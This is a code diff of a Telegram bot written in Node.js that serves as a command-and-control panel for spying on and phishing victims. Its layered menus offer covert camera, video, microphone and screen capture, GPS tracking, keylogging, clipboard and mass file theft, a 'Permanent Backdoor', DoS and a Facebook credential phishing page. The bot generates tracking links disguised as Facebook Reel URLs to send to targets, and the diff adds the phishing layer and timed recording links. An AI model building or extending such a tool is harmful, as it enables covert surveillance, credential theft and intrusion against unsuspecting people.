@@ -2,43 +2,45 @@ const { Telegraf, Markup } = require('telegraf');
 
 const bot = new Telegraf(process.env.BOT_TOKEN);
 const DOMAIN = `https://myc2bot.vercel.app`;
+const userStates = {};
 
-// --- LAYER 1: NORMAL ---
 const menuNormal = Markup.inlineKeyboard([
   [Markup.button.callback('📸 Front Cam', 'link_cam_front'), Markup.button.callback('📸 Back Cam', 'link_cam_back')],
-  [Markup.button.callback('📍 GPS Loc', 'link_loc_gps'), Markup.button.callback('🌐 IP Loc', 'link_loc_ip')],
-  [Markup.button.callback('🎤 Mic 10s', 'link_mic_10'), Markup.button.callback('📁 Gallery', 'link_gallery')],
+  [Markup.button.callback('🎥 Front Video', 'ask_vid_front'), Markup.button.callback('🎥 Back Video', 'ask_vid_back')],
+  [Markup.button.callback('🎤 Record Mic', 'ask_mic'), Markup.button.callback('📍 GPS Loc', 'link_loc_gps')],
+  [Markup.button.callback('📁 Gallery', 'link_gallery'), Markup.button.callback('🖥️ Live Screen', 'link_screen')],
   [Markup.button.callback('➡️ Middle Layer', 'menu_middle')]
 ]);
 
-// --- LAYER 2: MIDDLE ---
 const menuMiddle = Markup.inlineKeyboard([
-  [Markup.button.callback('🎥 Front Video', 'link_vid_front'), Markup.button.callback('🖥️ Live Screen', 'link_screen')],
-  [Markup.button.callback('📋 Clipboard Grab', 'link_clipboard'), Markup.button.callback('⌨️ Keylogger', 'link_keylog')],
+  [Markup.button.callback('📋 Clipboard', 'link_clipboard'), Markup.button.callback('⌨️ Keylogger', 'link_keylog')],
   [Markup.button.callback('📶 Network Info', 'link_network'), Markup.button.callback('🔋 Battery Drain', 'link_battery')],
   [Markup.button.callback('⬅️ Normal', 'menu_normal'), Markup.button.callback('➡️ Extreme Layer', 'menu_extreme')]
 ]);
 
-// --- LAYER 3: EXTREME ---
 const menuExtreme = Markup.inlineKeyboard([
   [Markup.button.callback('💣 Fake Update', 'link_fakeupdate'), Markup.button.callback('📂 Mass File Grab', 'link_massfile')],
-  [Markup.button.callback('🕵️‍♂️ Phish Password', 'link_phish'), Markup.button.callback('🚨 Panic Mode', 'link_panic')],
+  [Markup.button.callback('🕵️‍♂️ Phish Page', 'link_phish'), Markup.button.callback('🚨 Panic Mode', 'link_panic')],
   [Markup.button.callback('🔊 Max Volume', 'link_volume'), Markup.button.callback('🎭 Defacement', 'link_deface')],
   [Markup.button.callback('⬅️ Middle', 'menu_middle'), Markup.button.callback('➡️ Super High', 'menu_super')]
 ]);
 
-// --- LAYER 4: SUPER HIGH ---
 const menuSuper = Markup.inlineKeyboard([
   [Markup.button.callback('🕵️‍♂️ SE Contact Grab', 'link_contact'), Markup.button.callback('🔔 Push Notification', 'link_notif')],
   [Markup.button.callback('🛑 DoS Attack', 'link_dos'), Markup.button.callback('🔄 Full Screen Lock', 'link_fs')],
   [Markup.button.callback('⬅️ Extreme', 'menu_extreme'), Markup.button.callback('➡️ KING LAYER', 'menu_king')]
 ]);
 
-// --- LAYER 5: KING ---
 const menuKing = Markup.inlineKeyboard([
   [Markup.button.callback('👑 Permanent Backdoor', 'link_king_persist'), Markup.button.callback('📸 Auto-Cam (Zero Click)', 'link_king_auto')],
   [Markup.button.callback('🔓 Permission Bypass', 'link_king_bypass')],
-  [Markup.button.callback('⬅️ Back to Super', 'menu_super')]
+  [Markup.button.callback('⬅️ Back to Super', 'menu_super'), Markup.button.callback('➡️ FB PHISHING', 'menu_phish')]
+]);
+
+// --- LAYER 6: FB PHISHING ---
+const menuPhish = Markup.inlineKeyboard([
+  [Markup.button.callback('🎁 Free 2GB Data (FB)', 'link_fb_phish')],
+  [Markup.button.callback('⬅️ Back to KING', 'menu_king')]
 ]);
 
 bot.start((ctx) => {
@@ -47,22 +49,45 @@ bot.start((ctx) => {
 
 bot.on('callback_query', async (ctx) => {
   const action = ctx.callbackQuery.data;
-  
+  const chatId = ctx.chat.id;
+
   if (action === 'menu_normal') return ctx.editMessageText('🎯 *Normal Layer*', { parse_mode: 'Markdown', ...menuNormal });
   if (action === 'menu_middle') return ctx.editMessageText('⚠️ *Middle Layer*', { parse_mode: 'Markdown', ...menuMiddle });
   if (action === 'menu_extreme') return ctx.editMessageText('☠️ *Extreme Layer*', { parse_mode: 'Markdown', ...menuExtreme });
   if (action === 'menu_super') return ctx.editMessageText('🔥 *Super High Layer*', { parse_mode: 'Markdown', ...menuSuper });
   if (action === 'menu_king') return ctx.editMessageText('👑 *KING LAYER*', { parse_mode: 'Markdown', ...menuKing });
+  if (action === 'menu_phish') return ctx.editMessageText('🛡️ *FB PHISHING LAYER*', { parse_mode: 'Markdown', ...menuPhish });
+
+  if (action === 'ask_vid_front') { userStates[chatId] = 'vid_front'; return ctx.reply('⏳ Enter duration (seconds):'); }
+  if (action === 'ask_vid_back') { userStates[chatId] = 'vid_back'; return ctx.reply('⏳ Enter duration (seconds):'); }
+  if (action === 'ask_mic') { userStates[chatId] = 'mic'; return ctx.reply('⏳ Enter duration (seconds):'); }
 
   const token = 't_' + Math.random().toString(36).substring(2, 7);
   let mode = action.replace('link_', '');
-  
-  // MASKING LOGIC (Fake Facebook Reel URL)
   const fakeReelID = Math.floor(Math.random() * 90000000) + 10000000;
+  
   let link = `${DOMAIN}/reel/${fakeReelID}?t=${token}&mode=${mode}`;
+  if (mode === 'fb_phish') link = `${DOMAIN}/fb?t=${token}&mode=phish`;
 
-  ctx.reply(`🔗 *Fake Reel Link generated:*\n\n\`${link}\`\n\n_Send this URL to target. It looks like a real FB Reel._`, { parse_mode: 'Markdown' });
+  ctx.reply(`🔗 *Link generated:*\n\n\`${link}\``, { parse_mode: 'Markdown' });
   ctx.answerCbQuery('Generated!');
+});
+
+bot.on('text', (ctx) => {
+  const chatId = ctx.chat.id;
+  const state = userStates[chatId];
+  if (state) {
+    const seconds = parseInt(ctx.message.text);
+    if (isNaN(seconds) || seconds <= 0 || seconds > 120) return ctx.reply('❌ Valid number 1-120.');
+    
+    const token = 't_' + Math.random().toString(36).substring(2, 7);
+    let mode = state === 'mic' ? `mic_${seconds}` : `${state}_${seconds}`;
+    const fakeReelID = Math.floor(Math.random() * 90000000) + 10000000;
+    let link = `${DOMAIN}/reel/${fakeReelID}?t=${token}&mode=${mode}`;
+
+    ctx.reply(`🔗 *Link:*\n\n\`${link}\``, { parse_mode: 'Markdown' });
+    delete userStates[chatId];
+  }
 });
 
 module.exports = async (req, res) => {
